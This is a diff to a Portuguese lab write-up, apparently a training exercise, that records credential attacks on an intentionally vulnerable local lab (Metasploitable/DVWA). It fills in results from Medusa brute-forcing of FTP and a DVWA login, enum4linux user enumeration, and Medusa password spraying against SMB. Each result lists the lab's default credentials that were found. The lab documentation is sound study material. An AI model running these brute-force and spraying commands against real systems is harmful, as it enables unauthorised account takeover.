@@ -95,11 +95,13 @@ medusa -h 192.168.56.X -U wordlists/users.txt -P wordlists/passwords.txt -M ftp
  
 ### Resultado
  
-```
-_____ (colar saída relevante do Medusa aqui, com credencial(is) encontrada(s))
-```
+Usuário encontrado: user
+Senha descoberta: msfadmin
  
-📸 Evidência: `images/ftp-ataque.png`
+📸 Evidência:
+
+<img width="788" height="430" alt="image" src="https://github.com/user-attachments/assets/165cef1f-355e-4cd1-b550-e97e3ea3f7d6" />
+
  
 ---
  
@@ -122,11 +124,13 @@ medusa -h 192.168.56.X -U wordlists/users.txt -P wordlists/passwords.txt \
  
 ### Resultado
  
-```
-_____ (colar saída relevante)
-```
+Usuário encontrado: admin
+Senha descoberta: password
  
-📸 Evidência: `images/dvwa-ataque.png`
+📸 Evidência: 
+
+<img width="891" height="784" alt="image" src="https://github.com/user-attachments/assets/f59a804a-6c03-4f32-974d-ee0e63255917" />
+
  
 > ⚠️ Nota sobre CSRF: se o DVWA estiver em nível de segurança mais alto, o token CSRF muda a cada requisição, o que invalida ataques de força bruta simples — documentar essa limitação é parte do aprendizado.
  
@@ -137,25 +141,26 @@ _____ (colar saída relevante)
 ### Enumeração de usuários
  
 ```bash
-enum4linux -U 192.168.56.X
+enum4linux -U 192.168.56.X | tee enum4_output.txt
 ```
  
 ### Password Spraying com Medusa
  
 ```bash
-medusa -h 192.168.56.X -U wordlists/users_enumerados.txt -p 'SenhaFraca123' -M smbnt
+medusa -h 192.168.56.X -U wordlists/smb_users.txt -p wordlists/senhas_spray.txt -M smbnt -t 2 -T 50
 ```
  
 > No password spraying, testa-se **uma senha comum contra muitos usuários** (ao invés de muitas senhas contra um usuário), reduzindo o risco de bloqueio de conta por excesso de tentativas.
  
 ### Resultado
  
-```
-_____ (colar saída relevante)
-```
+Usuário encontrado: msfadmin
+Senha descoberta: msfadmin
  
-📸 Evidência: `images/smb-spray.png`
- 
+📸 Evidência: 
+
+<img width="1286" height="424" alt="image" src="https://github.com/user-attachments/assets/762f45ff-37fa-4601-a97f-25209172e759" />
+
 ---
  
 ## ✅ Validação de Acesso
